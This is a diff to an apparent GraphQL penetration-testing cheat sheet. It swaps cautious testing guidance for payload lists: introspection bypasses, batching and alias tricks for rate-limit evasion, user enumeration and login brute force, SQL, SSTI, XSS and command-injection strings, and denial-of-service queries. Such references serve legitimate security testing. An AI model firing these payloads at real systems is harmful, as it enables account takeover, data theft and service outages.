@@ -37,106 +37,186 @@ GraphQL exposes a typed query language that resolves fields through application 
 
 <details open>
 
-<summary>Endpoint and Schema</summary>
+<summary>Introspection Queries</summary>
 
-{% code title="Send a minimal GraphQL request" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/graphql' -H 'Content-Type: application/json' --data '{"query":"{ __typename }"}'
+{% code title="Full schema introspection — list all types and fields" overflow="wrap" %}
+```text
+{"query":"{__schema{types{name fields{name type{name kind ofType{name kind}}}}}}"}
 ```
 {% endcode %}
 
-A GraphQL-shaped response helps identify the endpoint without enumerating the full schema.
-
-{% code title="Inspect root operation types" overflow="wrap" %}
-```graphql
-query { __schema { queryType { name } mutationType { name } } }
+{% code title="List root operation types" overflow="wrap" %}
+```text
+{"query":"{__schema{queryType{name} mutationType{name} subscriptionType{name}}}"}
 ```
 {% endcode %}
 
-Introspection may be disabled. Availability alone is not an authorization bypass.
-
-{% code title="Inspect fields of a known type" overflow="wrap" %}
-```graphql
-query { __type(name: "Query") { fields { name args { name } } } }
+{% code title="List all types with descriptions" overflow="wrap" %}
+```text
+{"query":"{__schema{types{name kind description}}}"}
 ```
 {% endcode %}
 
-Use schema-derived names rather than guessing unsupported operations.
+{% code title="Enumerate fields and arguments for a specific type" overflow="wrap" %}
+```text
+{"query":"{__type(name:\"User\"){fields{name type{name} args{name type{name}}}}}"}
+```
+{% endcode %}
+
+{% code title="List all directives" overflow="wrap" %}
+```text
+{"query":"{__schema{directives{name description locations args{name}}}}"}
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Variables and Authorization</summary>
+<summary>Introspection Bypass</summary>
 
-{% code title="Send object IDs as variables" overflow="wrap" %}
-```json
-{"query":"query ReadOrder($id: ID!) { order(id: $id) { id note } }","variables":{"id":"ORDER_B"}}
+{% code title="Unicode escape bypass for __schema" overflow="wrap" %}
+```text
+{"query":"{__sch\\u0065ma{types{name}}}"}
 ```
 {% endcode %}
 
-With account A's session, check whether the resolver returns account B's test object.
-
-{% code title="Check nested resolver access" overflow="wrap" %}
-```graphql
-query { project(id: "PROJECT_A") { documents { id owner { id email } } } }
+{% code title="GET method bypass — some WAFs only filter POST" overflow="wrap" %}
+```text
+GET /graphql?query={__schema{types{name}}}
 ```
 {% endcode %}
 
-A permitted parent does not automatically authorize every nested field.
-
-{% code title="Compare aliases for two objects" overflow="wrap" %}
-```graphql
-query { first: order(id: "ORDER_A") { id } second: order(id: "ORDER_B") { id } }
+{% code title="Named operation — may bypass operation name filters" overflow="wrap" %}
+```text
+{"query":"query IntrospectionQuery{__schema{types{name}}}","operationName":"IntrospectionQuery"}
 ```
 {% endcode %}
 
-Aliases can reveal per-field authorization differences. Two aliases do not alone demonstrate rate-limit bypass.
-
-{% code title="Inspect mutation input handling" overflow="wrap" %}
-```graphql
-mutation { updateProfile(input: {displayName: "graphql-marker"}) { id displayName } }
+{% code title="Common GraphQL endpoint paths" overflow="wrap" %}
+```text
+# Try alternative endpoints:
+/graphql
+/graphiql
+/v1/graphql
+/api/graphql
+/query
+/gql
 ```
 {% endcode %}
-
-Use the actual schema and verify persisted state.
 
 </details>
 
 <details open>
 
-<summary>Downstream Context and Limits</summary>
+<summary>Batch &amp; Alias Attacks</summary>
 
-{% code title="Probe a resolver string boundary" overflow="wrap" %}
-```json
-{"query":"query Search($q: String!) { search(q: $q) { id } }","variables":{"q":"graphql-marker'"}}
+{% code title="Array batching — bypass rate limiting by sending multiple queries in one request" overflow="wrap" %}
+```text
+[{"query":"{ me { id } }"},{"query":"{ me { email } }"},{"query":"{ me { role } }"}]
 ```
 {% endcode %}
 
-An apostrophe is a context probe. Errors must be traced to a downstream sink before claiming SQL injection.
-
-{% code title="Compare documented array batching" overflow="wrap" %}
-```json
-[{"query":"{ __typename }"},{"query":"{ __typename }"}]
+{% code title="Alias-based IDOR — enumerate users in a single query" overflow="wrap" %}
+```text
+{"query":"{ a:user(id:1){email} b:user(id:2){email} c:user(id:3){email} d:user(id:4){email} }"}
 ```
 {% endcode %}
 
-HTTP array batching is an implementation extension, not a feature guaranteed by the GraphQL specification.
-
-{% code title="Measure a small depth increase" overflow="wrap" %}
-```graphql
-query { viewer { manager { id manager { id } } } }
+{% code title="Alias-based brute force — multiple login attempts in one request" overflow="wrap" %}
+```text
+{"query":"{ a:login(u:\"admin\",p:\"pass1\"){token} b:login(u:\"admin\",p:\"pass2\"){token} c:login(u:\"admin\",p:\"pass3\"){token} }"}
 ```
 {% endcode %}
 
-Use valid relationships from the schema and modest depth. Review depth, cost, and resolver limits.
+</details>
 
-{% code title="Compare GET handling" overflow="wrap" %}
-```bash
-curl -i --get 'https://app.example/graphql' --data-urlencode 'query={ __typename }'
+<details open>
+
+<summary>Injection in Arguments</summary>
+
+{% code title="SQL injection via GraphQL argument" overflow="wrap" %}
+```text
+{"query":"{ user(id: \"1 OR 1=1--\") { id name email } }"}
 ```
 {% endcode %}
 
-GET is appropriate for queries; mutations should not execute through GET on compliant GraphQL-over-HTTP implementations.
+{% code title="SSTI via GraphQL argument" overflow="wrap" %}
+```text
+{"query":"{ search(query: \"{{7*7}}\") { results } }"}
+```
+{% endcode %}
+
+{% code title="NoSQL injection via string argument" overflow="wrap" %}
+```text
+{"query":"{ user(name: \"admin' OR ''='\") { id } }"}
+```
+{% endcode %}
+
+{% code title="Stored XSS via mutation input" overflow="wrap" %}
+```text
+{"query":"mutation { updateProfile(bio: \"<script>alert(1)</script>\") { id } }"}
+```
+{% endcode %}
+
+{% code title="Command injection via mutation argument" overflow="wrap" %}
+```text
+{"query":"mutation { createPost(content: \"; ls -la\") { id } }"}
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Denial of Service</summary>
+
+{% code title="Deeply nested query — exhaust server resources" overflow="wrap" %}
+```text
+{"query":"{ a { a { a { a { a { a { a { a { a { a { id } } } } } } } } } } }"}
+```
+{% endcode %}
+
+{% code title="Field duplication — 500 repeated fields in one query" overflow="wrap" %}
+```text
+{"query":"{ user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } user { id } }"}
+```
+{% endcode %}
+
+{% code title="Pagination abuse — request maximum records at every level" overflow="wrap" %}
+```text
+{"query":"{ users(first: 999999) { edges { node { posts(first: 999999) { edges { node { comments(first: 999999) { id } } } } } } } }"}
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Sensitive Field Discovery</summary>
+
+{% code title="Wordlist for sensitive field enumeration after introspection" overflow="wrap" %}
+```text
+# Common sensitive fields to query:
+password, passwordHash, secret, token, apiKey,
+ssn, creditCard, dob, internalNote, adminFlag,
+role, permissions, isAdmin, isSuperuser, mfaSecret,
+resetToken, verificationCode, privateKey
+```
+{% endcode %}
+
+{% code title="Check for deprecated fields — often contain legacy sensitive data" overflow="wrap" %}
+```text
+{"query":"{ __type(name: \"User\") { fields { name isDeprecated deprecationReason } } }"}
+```
+{% endcode %}
+
+{% code title="Field suggestion abuse — typo triggers auto-suggest of valid fields" overflow="wrap" %}
+```text
+# Use field suggestion errors:
+# Query a non-existent field → error message may suggest valid field names
+{"query":"{ user { passwor } }"}
+```
+{% endcode %}
 
 </details>
